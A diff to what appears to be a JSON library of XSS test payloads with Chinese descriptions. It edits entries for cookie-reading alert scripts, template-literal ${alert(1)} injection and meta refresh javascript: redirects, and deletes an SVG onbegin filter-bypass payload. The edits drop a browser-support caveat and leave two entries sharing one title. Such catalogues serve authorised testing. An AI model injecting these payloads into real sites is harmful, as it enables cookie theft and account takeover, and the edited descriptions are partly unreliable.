@@ -19,8 +19,8 @@
       "id": "xss-cookie-display",
       "title": "读取 Cookie 验证",
       "category": "基础弹窗",
-      "code": "<script>alert(document.domain+\" | \"+document.cookie)</script>",
-      "desc": "验证脚本执行上下文与 Cookie 可读性，仅用于自有或授权目标。",
+      "code": "<script>alert('origin: '+location.origin+'\\ndomain: '+document.domain+'\\ncookie:\\n'+document.cookie.split('; ').join('\\n'))</script>",
+      "desc": "验证脚本执行上下文与 Cookie 可读性：弹窗按行输出 origin、domain 和每条 Cookie，便于判断执行位置与外带范围。Cookie 为空可能是全部设置了 HttpOnly，并不代表不存在 XSS；弹窗成功只证明脚本执行，不代表数据一定能外带。仅用于自有或授权目标。",
       "tags": ["xss", "cookie"],
       "vars": [],
       "risk": "attack",
@@ -391,10 +391,10 @@
     },
     {
       "id": "xss-js-template",
-      "title": "反引号内插值",
+      "title": "模板字符串插值",
       "category": "JS 输出",
       "code": "${alert(1)}",
-      "desc": "输入已位于服务端拼接的模板字符串内部时，补一个 ${...} 即可执行，无需闭合反引号。",
+      "desc": "输入位于反引号模板字符串中时，插值表达式会被直接求值。",
       "tags": ["xss", "js"],
       "vars": [],
       "risk": "attack",
@@ -499,7 +499,7 @@
       "title": "meta refresh 跳转伪协议",
       "category": "标签变体",
       "code": "<meta http-equiv=\"refresh\" content=\"0;url=javascript:alert(1)\">",
-      "desc": "可注入 meta 标签时使用；现代 Chrome、Firefox 已拦截 javascript: 形式的 refresh 跳转，该写法主要对旧版 IE 等环境有效。",
+      "desc": "可注入 head 或允许 meta 标签时使用，不依赖事件属性。",
       "tags": [
         "xss",
         "meta"
@@ -599,29 +599,14 @@
     },
     {
       "id": "xss-js-template-inject",
-      "title": "模板字符串整段注入",
+      "title": "模板字符串插值",
       "category": "JS 输出",
       "code": "`${alert(1)}`",
-      "desc": "输出点允许写入完整反引号时，直接构造模板字符串并插值执行。",
+      "desc": "输出点落在模板字符串内部时，直接插值即可执行，不需要闭合引号。",
       "tags": [
         "xss",
         "js",
         "template"
-      ],
-      "vars": [],
-      "risk": "attack",
-      "source": "PayloadsAllTheThings"
-    },
-    {
-      "id": "xss-svg-animate",
-      "title": "SVG animate 事件",
-      "category": "事件绕过",
-      "code": "<svg><animate onbegin=alert(1) attributeName=x dur=1s>",
-      "desc": "黑名单只拦 onload、onerror 等常见事件时，可用 SVG animate 的 onbegin 触发。",
-      "tags": [
-        "xss",
-        "svg",
-        "event"
       ],
       "vars": [],
       "risk": "attack",
